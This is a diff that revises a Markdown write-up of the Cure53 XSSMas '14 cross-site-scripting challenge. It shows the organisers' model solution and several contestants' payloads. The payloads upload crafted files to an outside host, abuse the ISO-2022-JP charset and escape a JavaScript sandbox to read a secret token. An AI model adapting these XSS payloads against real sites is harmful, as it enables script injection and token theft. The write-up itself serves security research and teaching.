@@ -1,3 +1,5 @@
+# Cure53 XSSMas Challenge '14 Writeup
+
 ## Introduction
 
 This is the writeup of the Cure53 XSSMas Challenge '14. Shown below is the source code of the challenge arena, a high-level explanation of what steps were necessary to solve it and a list of naughtiness we implemented to make the contestants lives a bit harder and wreak havoc, grief and misery upon all those who dared to participate. 
@@ -165,9 +167,7 @@ Shown below is the model solution we used a sanity check and proof-of-concept th
 
 ```html
 <script>navigator.sendBeacon(q='//heideri.ch/alpudo?charset=iso-2022-jp',
-_=new FormData,_.append('file',Blob(),'#$B .onclick=location="javascript:'<svg%20onload=with(new(XMLHttpRequest))
-open(%22get%22,%22'+encodeURIComponent(q).replace('.','%2e')+'%22,0),
-send(),alert(response[%22substr%22](5631,32))>''));
+_=new FormData,_.append('file',Blob(),'#$B .onclick=localStorage[0]=offsetParent["innerHTML"]["slice"](173,213),location="javascript:\'<svg%20onload=alert(localStorage[0]))>\''));
 setTimeout('location=q',2e3)</script>
 ```
 
@@ -183,7 +183,7 @@ What we believed to be necessary to solve the challenge were the following steps
  * Bypass some XSS protections using the charset
  * Run into a JavaScript sandbox
  * Bypass that via `window.location` string assignment
- * Then access the token by reading it via AJAX
+ * Then access the token with unprotected properties
  * On the way there, bypass all the nastiness we hid to confuse people
 
 Easy, right? :) So, in essence it was an upload-charset-sandbox challenge.
@@ -278,18 +278,19 @@ Gábor's approach was mind blowing for us as he used a completely different and 
 
 URL: http://goo.gl/LNV68f
 
-### Ben Hayak, 364 bytes, Chrome!
+### Ben Hayak, 364 bytes, Chrome and Firefox!
 
 ```javascript
 https://cure53.de/xmas2014/?it=PHN2Zy9vbmxvYWQ9ZXZhbCgiLyoiK2xvY2F0aW9uKT4=#*/f=new
-FormData(u="//heideri.ch/alpudo?charset=ISO-2022-JP");f.append("file",new
+FormData(u="//heideri.ch/alpudo?charset=ISO-2022-JP");
+f.append("file",new
 File([a=new
 XMLHttpRequest,a.withCredentials=setTimeout('location=u',3E3),a.open("POST",u)],"
 $B.onmouseover=innerHTML='<iframe>';lastChild['contentWindow']['alert'](parentNode['innerHTML']['substr'](171,43))
 style=zoom:99 "));a.send(f)
 ```
 
-Ben was the first to solve the challenge. His solution works in both Chrome and Firefox!
+Ben was the first to solve the challenge. His submission works on both Chrome and Firefox!
 
 URL: http://goo.gl/FBVdKi
 
@@ -309,8 +310,7 @@ Decoded version:
 <svg/onload=go()><script>
 function go() {
 var x = new XMLHttpRequest;x.open('POST', '//heideri.ch/alpudo');
-x.send("name=\"file\"; filename=\"$B.onclick=alert(document['scripts'][0]['innerHTML'])
-x=this['previousSibling']['previousSibling']['previousSibling']['previousSibling']['previousSibling']['previousSibling']['previousSibling']['innerHTML'];\"\r\n");
+x.send("name=\"file\"; filename=\"$B.onclick=alert(document['scripts'][0]['innerHTML'])x=this['previousSibling']['previousSibling']['previousSibling']['previousSibling']['previousSibling']['previousSibling']['previousSibling']['innerHTML'];\"\r\n");
 location.href='//a@heideri.ch/alpudo?charset=ISO-2022-JP';};
 </script>
 ```
@@ -321,7 +321,7 @@ URL: http://goo.gl/KQVqJ9
 
 The challenge experienced some turbulence because of the questions, what kind of user interaction we allow. In fact, we allowed user interaction from the start but only stated in the rules that it's not required. That was not ideal, we should have been more clear with that as, understandably, some contestants were pissed off. 
 
-Another f***up we delivered was not to test the sandbox for the challenge on IE10. But permitted IE10 to be used. And then had to tell people that their solutions are not valid because... we messed up. We are sorry for that but hope that we managed to save ourselves with some smart rhetorics and a prize update to keep things as fair as possible. So, thanks to those who wasted time on our mistakes and still continued playing, you're the real MVP!
+Another f***up we delivered was not to test the sandbox for the challenge on IE10. But permitted IE10 to be used. And then had to tell people that their solutions are not valid because... we messed up. We are sorry for that but hope that we managed to save ourselves with some smart rhetorics and a prize update to keep things as fair as possible. So, thanks to those who wasted time on our mistakes and still continued playing, you're the real MVP :)
 
 We hope everyone had fun. We did, hell, and we learned a lot! Now we hope you did too by reading this write-up :) 
 
